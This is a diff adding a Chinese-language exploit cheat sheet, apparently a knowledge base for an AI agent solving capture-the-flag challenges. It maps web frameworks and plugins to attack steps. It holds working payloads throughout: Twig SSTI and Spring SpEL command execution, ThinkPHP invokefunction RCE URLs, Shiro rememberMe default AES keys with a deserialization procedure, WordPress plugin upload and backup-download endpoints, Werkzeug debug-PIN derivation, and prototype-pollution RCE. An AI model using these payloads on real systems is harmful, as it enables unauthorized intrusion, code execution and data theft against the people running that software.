@@ -1,0 +1,30 @@
+# 组件漏洞离线速查（cve_advisories）
+
+使用说明：发现具体组件名或版本号时先 `search_docs("cve_advisories <组件名>")` 检索本表，再按验证入口打点实证。
+
+## WordPress 插件已知高危与验证入口（wordpress plugin backup file manager unauthorized upload）
+指纹：`/wp-content/plugins/<slug>/` 404 差异、`readme.txt` 版本、`wp-json/wp/v2/plugins`。高危插件类：备份类（UpdraftPlus <1.22.16 `?page=updraftplus&action=backup` 管理员外任意备份下载、`wp-admin/admin-post.php?page=updraftplus&action=downloadlog` 日志泄露）、文件管理类（File Manager `elFinder` 未授权命令、旧版任意文件写）。任意文件上传/未授权导出类：先 `ffuf` 枚举 `plugins/<slug>/` 下 `upload|export|ajax|admin-ajax` 端点，再用 `batch_probe fuzz_payloads` 对 `action` 参数词表打 `wp-admin/admin-ajax.php`。命中线索即 `code_inspect read_lines` 逐文件看 Flag。
+
+## WordPress 备份与文件管理插件 CVE 摘要（wordpress backup migration duplicator file manager versions）
+备份类：UpdraftPlus 1.16.7（CVE-2020-11738）未授权备份下载，入口 `wp-admin/admin-post.php?page=updraftplus&action=backupnextstep` 或 `&action=downloadlog`；Duplicator 1.3.26/1.4.7 前（CVE-2022-2551/目录穿越）读 `?action=duplicator_download` 与 `/backups-dup-lite/` 目录直列；All-in-One WP Migration <7.62 导出包未授权落地 `/wp-content/ai1wm-backups/`。文件管理类：WP File Manager（mndpsingh287）<6.0（CVE-2020-25213）`/wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php` 上传 shell（elFinder 命令直投）；<7.7 同路径未授权任意命令。Backup Migration 1.0.7~1.0.8（CVE-2023-6497）`/wp-content/plugins/backup-backup/includes/backup-heart.php` 未授权 RCE。核验入口：`ffuf` 打 `plugins/<slug>/readme.txt` 抓 `Stable tag:` 版本号 → 对照 `search_docs("cve_advisories <slug> <版本>")` → `batch_probe fuzz_payloads` 并发投上述端点变体。命中线索即 `code_inspect read_lines` 看备份包/上传目录收 Flag。
+
+## Twig SSTI 版本差异与受限绕过（twig ssti version map filter sort sandbox）
+指纹：报错含 `Twig Error`、`Unexpected token "name"`。Twig 1.x：`{{_self.env.setFilter/_self.env.getFilter}}` 直 RCE；Twig 2.x：`{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}`；Twig 3.x（3.0~3.11）：非沙箱 `{{['id']|filter('system')}}`、`{{['id']|map('system')|join}}`、`{{['id']|sort('system')}}`；3.12+ `filter/map/sort` 回调收紧 → 回退 `{{attribute()}}` 反射或找全局对象。`_` 被禁时用 `{% apply system('id') %}x{% endapply %}`（2.x）或 `|filter` 数组回调；`{%` 被禁则只剩 `{{ }}` 表达式路线。判定：回显 `uid=` 即 RCE。
+
+## Spring Boot Actuator 暴露利用链（spring boot actuator env heapdump spel）
+指纹：`/actuator` 返回 `HATEOAS` 端点列表，或 banner `Spring Framework`。顺序：`/actuator/mappings` 拿全路由表 → `/actuator/env` 看配置（敏感值常 `******` 占位但结构可读）→ `/actuator/heapdump` 下载后 `python_exec` `strings|grep` 提 `flag`/`password`/`secret`（JDK7~8 也可 OGNL 工具链，优先内存直 grep）→ `/actuator/gateway/routes`（Spring Cloud Gateway SpEL：`filters` 注入 `#{T(java.lang.Runtime)...}` 后 `/actuator/gateway/refresh` 触发）→ `jolokia`/`/actuator/restart`。SpEL 反射族：`T(java.lang.Runtime).getRuntime().exec(new String[]{"sh","-c",cmd})`，被禁用 `T` 时用 `"".class.forName('javax.script.ScriptEngineManager')`。成功判定：heapdump 内 Flag 或 SpEL 命令回显。
+
+## Shiro rememberMe 反序列化（shiro rememberme aes key deserialize）
+指纹：响应头 `Set-Cookie: rememberMe=deleteMe`（错误密码登录必触发）即 Shiro。利用：AES-CBC/GCM + 默认密钥列表（`kPH+bIxk5D2deZiIxcaaaA==`、`2AvVhdsgUs0FSA3SDFAdag==`、`wGiHplamyXlVB11XWofREg==` 等约 20 条）逐个试；`python_exec` 构造序列化 payload（容器无 ysoserial → 手拼 `CommonsBeanutils`/`CC` gadget 字节流），`AES.new(key, CBC, iv=key前16)` 加密 base64 后作为 `rememberMe` Cookie 投递。观察 `deleteMe` 是否消失 + 报错栈 gadget 类名。Shiro 721 长链需 padding 逐块适配。默认 key 处理流程（固定顺序，禁止跳步）：① 错密码登录确认 `deleteMe` → ② 逐条 `b64decode` 默认 key 得 16 字节 AES key → ③ payload 序列化字节流 `AES.new(key, AES.MODE_CBC, iv=key[:16])` 加密（GCM 版本则 `MODE_GCM` 零 nonce，密文含 16 字节 tag）→ ④ `RememberMe=<base64(iv+密文)>` 整串投 Cookie → ⑤ 命中信号：响应**无 deleteMe**、或 500 栈出现 gadget 类名（`CommonsBeanutils`/`InvokerTransformer`）即 key 正确；⑥ 仍 `deleteMe` 记 `rule_out`，转查 `/shiro.ini`、`securityManager.rememberMeManager.cipherKey` 源码与 env。
+
+## ThinkPHP RCE 路由特征（thinkphp rce invokefunction router dispatch）
+指纹：报错含 `ThinkPHP`、`Think\`、模板 `ThinkPHP 5` 页面，或 URL 形如 `/index.php?s=/module/...`。TP5.x 经典：`/index.php?s=index/think\app/invokefunction&function=call_user_func_array&vars[0]=system&vars[1][]=id`（5.0.x 未路由）；TP5.0/5.1 通用：`?s=/index/\think\app/invokefunction...`；TP6：多语言 `?lang=../../think/vendor/monolog/...` 文件包含或 `session` 反序列化；TP 5.1 SQL 注入 `?username[0]=not like&username[1][0]=%%` 链文件写。特征命中后 `batch_probe fuzz_payloads` 并发投上述变体看 `uid=` 回显。版本路由特征差异：TP 5.0.x（≤5.0.23）`?s=/index/\think\app/invokefunction&function=call_user_func_array&vars[0]=system&vars[1][]=id`（正斜杠写法 `\think\app` 必带反斜杠类名）；TP 5.1.x（≤5.1.41）改 `?s=index/\think\Container/invokeFunction` 或 `\think\view\driver\Php`；TP 3.x 路由 `?m=Home&c=Index&a=Index`，日志文件 `/Application/Runtime/Logs/Home/yy_mm_dd.log` 可包含 Getshell；TP 6.x 无 `?s=` 路由，转多语言加载 `?lang=../../think/lang/../../runtime/log` 包含或反序列化 `session`。报错页直接含 Flag 的先 `read_lines` 精读。
+
+## Django debug 页与 SECRET_KEY 泄露利用（django debug page secret_key session serialize sign）
+指纹：`ALLOWED_HOSTS` 400 页、`DisallowedHost`、traceback 含 `Django Version:` 与 settings 全文。debug 页价值：settings 区块直接回显 `SECRET_KEY`/`DATABASES` 密码 → 记 `fact`。SECRET_KEY 利用：伪造 `sessionid`（`python_exec` 用 `django.core.signing` 同逻辑签名攻击者自写 session，配合 pickle 反序列化链需服务端 `PickleSerializer`）；或签名 `X-Frame`/password-reset token 重置 admin。`/admin/` 命中后逐 model 看 Flag 字段。404 debug 页还能测路径映射与 `URLconf` 全路由。
+
+## Flask/Jinja2 debug PIN 与 SSTI（flask debug pin werkzeug console ssti）
+指纹：响应头 `Server: Werkzeug/x.y`、报错页出现可交互 console（`Traceback ... console`）。debug PIN 爆破：`python_exec` 按 `werkzeug.security.generate_pin` 算法拼 PIN 材料（`username`、`modname`、`getattr(app,'__name__',...)`、`mac` 地址从 `/sys/class/net/eth0/address`、机器 id `/etc/machine-id`/`/proc/self/cgroup`，经 LFI 读入）本地算出 PIN 后访问 `/console` 执行 RCE。无 debug 则走 SSTI 链（见 xss_ssti_deser.md Jinja2 节）。判定：console 返回 `>>>` 后 `print(open('/flag').read())`。
+
+## Node/Express 原型污染与 SSRF-模板（node express prototype pollution ssrf template ejs pug)
+指纹：响应头 `X-Powered-By: Express`、报错含 `at <anonymous> (node:internal`。原型污染入口：合并/深拷贝函数吃 JSON 时投 `{"__proto__":{"polluted":"1"}}` 后再探测全局行为（污染 `__proto__.token`/`exposedHeaders` 可越权或改路由）；`child_process` 类 spawn 选项污染 `__proto__.NODE_OPTIONS=--require=/proc/self/environ` + `env` 可控时 RCE。模板引擎：EJS `?name=<%- ... %>` 或 `outputFunctionName` 污染链（Pug/Qejs 同理）；SSRF 注入模板变量时先 `callback_listener` 外带验证可控位。`python_exec` 单 socket 做污染+RCE 两步验证，命中即读环境变量找 Flag。
